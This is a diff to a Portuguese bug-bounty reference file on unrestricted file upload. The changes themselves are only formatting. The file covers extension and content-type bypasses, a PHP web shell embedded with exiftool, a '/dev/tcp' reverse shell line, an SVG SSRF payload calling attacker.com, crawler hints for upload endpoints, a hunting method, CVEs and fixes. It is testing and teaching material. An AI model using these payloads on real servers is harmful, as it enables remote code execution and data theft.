@@ -10,9 +10,11 @@ vrt_id: "server_security_misconfiguration.unrestricted_file_upload"
 ---
 
 ## Summary
+
 Validacao insuficiente de uploads permite enviar arquivos com extensoes executaveis (.php, .jsp, .aspx), content-type spoofado ou magic bytes manipulados, levando a execucao remota de codigo (RCE) quando o arquivo e servido pelo web server.
 
 ## Description
+
 Unrestricted file upload ocorre quando o servidor aceita uploads sem validar adequadamente extensao, content-type e conteudo do arquivo. O atacante envia um arquivo com codigo malicioso (web shell) disfarçado por tecnicas de bypass:
 
 - **Double extension:** `shell.php.jpg` -- Apache com misconfiguracao processa `.php` mesmo com extensao adicional.
@@ -28,6 +30,7 @@ Unrestricted file upload ocorre quando o servidor aceita uploads sem validar ade
 Apos upload, o atacante acessa o arquivo diretamente para executar o codigo, ou combina com LFI para inclusao.
 
 ## Impact
+
 - Execucao remota de codigo (RCE) no servidor.
 - Web shell persistente com acesso completo ao filesystem e comandos.
 - Leitura de credenciais, chaves privadas e dados sensiveis do servidor.
@@ -36,7 +39,8 @@ Apos upload, o atacante acessa o arquivo diretamente para executar o codigo, ou 
 - Negacao de servico via upload de arquivos grandes (zip bomb, pixel flood).
 
 ## Payloads and Bypasses
-```
+
+```http
 # -- Extension bypass --
 shell.php.jpg
 shell.php.png
@@ -121,6 +125,7 @@ exiftool -Comment='<?php system($_GET["c"]); ?>' image.jpg
 ```
 
 ## Target Context (Crawler Hints)
+
 - **Parametros comuns:** `file`, `upload`, `attachment`, `image`, `document`, `avatar`, `media`, `data`.
 - **Paths comuns:** `/upload`, `/api/upload`, `/files`, `/attachments`, `/media`, `/images`, `/api/files`, `/api/attachments`, `/api/images`, `/api/media`, `/avatar`, `/api/avatar`.
 - **Sinais:** forms com `enctype="multipart/form-data"`; `<input type="file">`; resposta com path/URL do arquivo apos upload; diretorio de uploads acessivel (`/uploads/`, `/media/`, `/files/`).
@@ -136,6 +141,7 @@ exiftool -Comment='<?php system($_GET["c"]); ?>' image.jpg
 | CVE-2024-4577 | PHP CGI | 2024 | Argument injection via upload de arquivo em Windows com locale japones permite RCE | Upload + arg injection |
 
 ## Escalation Techniques
+
 - **Web shell para RCE:** apos upload bem-sucedido de `.php`/`.jsp`/`.aspx`, acessar diretamente para executar comandos (`shell.php?c=whoami`). Escalar para reverse shell com `bash -i >& /dev/tcp/IP/PORT 0>&1`.
 - **XSS via SVG/HTML:** upload de SVG com `onload="alert(document.domain)"` ou HTML com JavaScript -- funciona quando arquivos sao servidos do mesmo dominio com Content-Type correto.
 - **SSRF via processamento de imagem:** se o servidor processa imagens com ImageMagick, usar payload SVG/MVG que faz request externo (`<image xlink:href="http://attacker.com/ssrf">`). CVE-2016-3714 (ImageTragick).
@@ -151,6 +157,7 @@ exiftool -Comment='<?php system($_GET["c"]); ?>' image.jpg
 - **CSP bypass via upload:** upload de arquivo JS para o mesmo dominio permite bypass de Content-Security-Policy que confia em self. H1: Rocket.Chat #1380157.
 
 ## Hunting Methodology
+
 1. Localizar todas as funcionalidades de upload -- forms com `enctype="multipart/form-data"`, endpoints de API (`/api/upload`, `/api/files`), upload de avatar/foto de perfil, import de CSV/XML.
 2. Fazer upload de arquivo legitimo (.jpg, .png) e observar onde o arquivo e armazenado -- verificar se o path/URL e retornado na resposta e se e acessivel diretamente.
 3. Testar restricao de extensao: enviar `shell.php` e observar se e rejeitado. Se sim, tentar bypasses em ordem: double extension (`.php.jpg`), null byte (`.php%00.jpg`), case variation (`.PhP`), extensoes alternativas (`.phtml`, `.php5`).
@@ -161,6 +168,7 @@ exiftool -Comment='<?php system($_GET["c"]); ?>' image.jpg
 8. Testar .htaccess upload se Apache -- se aceito, enviar com `AddType application/x-httpd-php .jpg` e depois upload de `.jpg` com payload PHP.
 
 ## False Positive Indicators
+
 - Upload aceita o arquivo mas armazena em diretorio sem execucao (bucket S3, GCS, CDN separado) -- arquivo nao e executavel mesmo com extensao perigosa.
 - Arquivo e renomeado para hash aleatorio com extensao fixa (ex.: `a1b2c3d4.jpg`) -- extensao original ignorada pelo servidor.
 - Arquivo e reprocessado por biblioteca de imagem (ImageMagick, libvips, Pillow) que remove metadata e payload embutido -- PHP em EXIF/comment e perdido.
@@ -186,6 +194,7 @@ exiftool -Comment='<?php system($_GET["c"]); ?>' image.jpg
 | #223203 | Shopify | 40 | $0 | SVG SSRF em upload de imagem |
 
 ## Recommendation
+
 1. Validar extensao server-side com allowlist (nao blocklist). Permitir apenas extensoes seguras (.jpg, .png, .gif, .pdf).
 2. Renomear uploads para nomes aleatorios com extensao fixa (`UUID.jpg`).
 3. Armazenar uploads fora do web root ou em servico de storage externo (S3, GCS).
